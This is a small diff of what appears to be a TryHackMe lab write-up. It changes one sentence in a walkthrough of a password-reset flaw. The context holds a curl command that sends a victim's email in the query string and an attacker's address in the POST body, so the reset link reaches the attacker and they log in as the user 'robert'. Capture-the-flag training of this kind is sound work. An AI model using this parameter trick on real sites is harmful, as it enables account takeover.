@@ -16,6 +16,6 @@ We are now going to find a bug in the code to avoid the authentication process
 
 user@tryhackme:~$ curl 'http://10.10.212.112/customers/reset?email=robert@acmeitsupport.thm' -H 'Content-Type: application/x-www-form-urlencoded' -d 'username=robert&email=test@customer.acmeitsupport.thm'
 
-3. I receive a reset email and click on the link
+3. We receive a reset email and click on the link
 4. Now we are logged in as Roberts and the flag in support tickets can be seen
 
